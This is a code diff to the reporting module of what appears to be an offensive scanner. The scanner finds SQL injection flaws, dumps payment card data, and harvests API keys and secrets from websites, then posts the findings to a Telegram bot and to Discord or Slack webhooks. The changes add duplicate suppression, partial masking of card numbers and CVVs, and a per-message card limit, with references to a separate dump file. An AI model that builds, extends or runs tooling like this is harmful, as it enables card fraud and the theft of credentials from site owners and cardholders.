@@ -246,6 +246,8 @@ class TelegramReporter:
         self._findings_log: List[Dict] = []
         # v7.0 F.4: webhook notifier
         self._webhooks = WebhookNotifier(discord_webhook, slack_webhook)
+        # v9.5: Message-level dedup — prevent sending identical findings twice
+        self._reported_hashes: set = set()
         
         if HAS_TELEGRAM:
             from telegram.request import HTTPXRequest
@@ -673,6 +675,10 @@ class TelegramReporter:
             key_value: The actual key value
             extra: Additional info
         """
+        # v9.5: Dedup by URL + key type + key value
+        if self._dedup_key("gateway", url, f"{key_type}|{key_value[:20]}"):
+            return
+
         self.stats.gateways_found += 1
         
         icon = "🔑"
@@ -705,6 +711,34 @@ class TelegramReporter:
         self._log_finding("gateway", url, _sev_label, _sev_score,
                           {"type": key_type, "secret": _is_secret})
 
+    def _dedup_key(self, finding_type: str, url: str, extra: str = "") -> bool:
+        """v9.5: Check if this finding was already reported. Returns True if duplicate."""
+        import hashlib as _hl
+        _h = _hl.md5(f"{finding_type}|{url}|{extra}".encode()).hexdigest()
+        if _h in self._reported_hashes:
+            return True
+        self._reported_hashes.add(_h)
+        return False
+
+    @staticmethod
+    def _mask_card_value(key: str, value: str) -> str:
+        """v9.5: Mask sensitive card data for Telegram messages."""
+        import re as _re
+        v = str(value)
+        k = key.lower()
+        # Mask full card numbers: show first 6 + last 4
+        if k in ('number', 'card_number', 'pan', 'cardnumber', 'cc_number') or _re.match(r'^[3-6]\d{12,18}$', v.replace(' ', '').replace('-', '')):
+            digits = _re.sub(r'[\s\-]', '', v)
+            if len(digits) >= 13 and digits.isdigit():
+                return f"{digits[:6]}{'*' * (len(digits) - 10)}{digits[-4:]}"
+        # Mask CVV completely
+        if k in ('cvv', 'cvc', 'cvv2', 'cvc2', 'security_code'):
+            return '***'
+        # Mask track data: show first 10 chars only
+        if 'track' in k:
+            return v[:10] + '...[MASKED]'
+        return v
+
     async def report_card_data(self, url: str, cards: List[Dict]):
         """Report found card data.
         
@@ -712,12 +746,21 @@ class TelegramReporter:
             url: Source URL
             cards: List of card data dictionaries
         """
+        # v9.5: Dedup — skip if we already reported cards from this URL
+        if self._dedup_key("card_data", url):
+            logger.debug(f"[Reporter] Skipping duplicate card report for {url[:60]}")
+            return
+
         self.stats.card_data_found += len(cards)
 
         # v7.0 F.2: severity scoring — card data is always critical
         _sev_score, _sev_label, _sev_emoji = vuln_score(
             vuln_type="sqli", card_data=True, data_found=True, dump_success=True,
         )
+        
+        # v9.5: Cap at 5 cards per message to avoid giant messages
+        _display_cards = cards[:5]
+        _remaining = len(cards) - len(_display_cards)
         
         text = (
             f"💳 <b>CARD DATA FOUND</b> 💳\n"
@@ -729,11 +772,16 @@ class TelegramReporter:
             f"\n"
         )
         
-        for i, card in enumerate(cards, 1):  # All cards, no limit
+        for i, card in enumerate(_display_cards, 1):
             text += f"<b>#{i}</b>\n"
             for key, value in card.items():
-                text += f"  {html.escape(str(key))}: <code>{html.escape(str(value))}</code>\n"
+                # v9.5: Mask sensitive values before sending
+                masked = self._mask_card_value(key, str(value))
+                text += f"  {html.escape(str(key))}: <code>{html.escape(masked)}</code>\n"
             text += "\n"
+        
+        if _remaining > 0:
+            text += f"<i>...and {_remaining} more entries (see dump file)</i>\n"
         
         text += f"\n#carddata #dump #{self.stats.card_data_found}"
         
@@ -754,6 +802,10 @@ class TelegramReporter:
             details: Additional details
             port_data: List of {port, service, banner} dicts from port scanner
         """
+        # v9.5: Dedup by URL + param + injection type
+        if self._dedup_key("sqli", url, f"{param}|{injection_type}"):
+            return
+
         self.stats.sqli_vulns_found += 1
 
         # v7.0 F.2: severity scoring
@@ -912,6 +964,10 @@ class TelegramReporter:
             secret_value: The actual value
             category: Category (gateway, cloud, database, etc.)
         """
+        # v9.5: Dedup by URL + secret type + value prefix
+        if self._dedup_key("secret", url, f"{secret_type}|{secret_value[:20]}"):
+            return
+
         self.stats.secrets_found += 1
         
         category_icons = {
